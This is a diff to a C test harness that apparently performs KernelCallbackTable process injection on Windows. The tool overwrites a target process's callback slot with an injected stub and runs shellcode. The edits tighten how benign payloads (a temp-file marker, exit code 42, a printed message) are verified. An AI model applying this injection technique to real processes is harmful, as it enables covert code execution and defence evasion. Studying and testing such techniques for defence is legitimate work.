@@ -721,6 +721,22 @@ int main(int argc, char **argv)
     }
     printf("[+] OpenProcess: success (no PROCESS_CREATE_THREAD)\n");
 
+    /* Remove any stale side-effect marker so verification cannot false-pass. */
+    if (result_check && strcmp(result_check, "create_temp_file") == 0) {
+        WCHAR temp_dir[MAX_PATH + 1];
+        WCHAR stale[MAX_PATH + 64];
+        DWORD n = GetTempPathW(MAX_PATH, temp_dir);
+        if (n == 0 || n >= MAX_PATH) {
+            fprintf(stderr, "[-] GetTempPathW failed; cannot verify create_temp_file\n");
+            goto cleanup;
+        }
+        swprintf(stale, sizeof(stale) / sizeof(stale[0]),
+                 L"%ls%lu.txt", temp_dir, (unsigned long)target_pid);
+        if (DeleteFileW(stale)) {
+            printf("[*] removed pre-existing temp marker %ls\n", stale);
+        }
+    }
+
     /* 3. Query target PEB and read PEB+0x58 KernelCallbackTable pointer. */
     ZeroMemory(&pbi, sizeof(pbi));
     status = g_pNtQueryInformationProcess(h_proc, ProcessBasicInformation,
@@ -823,10 +839,10 @@ int main(int argc, char **argv)
            (unsigned long long)(data_addr + STATE_OFFSET));
 
     /* 5. Overwrite the KernelCallbackTable slot with our wrapper stub. */
+    patched = TRUE;
     if (!patch_callback_entry(h_proc, entry_addr, code_addr, NULL)) {
         goto cleanup;
     }
-    patched = TRUE;
     printf("[+] KernelCallbackTable[%lu]: 0x%llx -> 0x%llx\n",
            callback_index, (unsigned long long)orig_callback,
            (unsigned long long)code_addr);
@@ -921,17 +937,26 @@ verify:
     if (result_check && strcmp(result_check, "create_temp_file") == 0) {
         WCHAR temp_dir[MAX_PATH + 1];
         WCHAR path[MAX_PATH + 64];
-        DWORD n = GetTempPathW(MAX_PATH, temp_dir);
-        if (n > 0 && n < MAX_PATH) {
-            swprintf(path, sizeof(path) / sizeof(path[0]),
-                     L"%ls%lu.txt", temp_dir, (unsigned long)target_pid);
-            if (GetFileAttributesW(path) != INVALID_FILE_ATTRIBUTES) {
-                wprintf(L"[+] verified temp file created: %ls\n", path);
-            } else {
-                fprintf(stderr, "[-] expected temp file not found for pid %lu\n",
-                        (unsigned long)target_pid);
-                goto cleanup;
-            }
+        DWORD n;
+        if (state != STATE_DONE || process_exited) {
+            fprintf(stderr, "[-] create_temp_file payload did not complete cleanly "
+                            "(state=%lu, exited=%d)\n",
+                    (unsigned long)state, process_exited);
+            goto cleanup;
+        }
+        n = GetTempPathW(MAX_PATH, temp_dir);
+        if (n == 0 || n >= MAX_PATH) {
+            fprintf(stderr, "[-] GetTempPathW failed; cannot verify create_temp_file\n");
+            goto cleanup;
+        }
+        swprintf(path, sizeof(path) / sizeof(path[0]),
+                 L"%ls%lu.txt", temp_dir, (unsigned long)target_pid);
+        if (GetFileAttributesW(path) != INVALID_FILE_ATTRIBUTES) {
+            wprintf(L"[+] verified temp file created: %ls\n", path);
+        } else {
+            fprintf(stderr, "[-] expected temp file not found for pid %lu\n",
+                    (unsigned long)target_pid);
+            goto cleanup;
         }
     } else if (result_check && strcmp(result_check, "exit_error") == 0) {
         if (!process_exited) {
@@ -950,6 +975,14 @@ verify:
             goto cleanup;
         }
         printf("[+] verified target terminated by shellcode with exit code 42\n");
+    } else if (result_check && strcmp(result_check, "print_message") == 0) {
+        if (state != STATE_DONE || process_exited) {
+            fprintf(stderr, "[-] print_message payload did not complete cleanly "
+                            "(state=%lu, exited=%d)\n",
+                    (unsigned long)state, process_exited);
+            goto cleanup;
+        }
+        printf("[+] print_message payload completed (state=DONE)\n");
     } else if (state != STATE_DONE && !process_exited) {
         fprintf(stderr, "[-] payload execution marker not observed\n");
         goto cleanup;
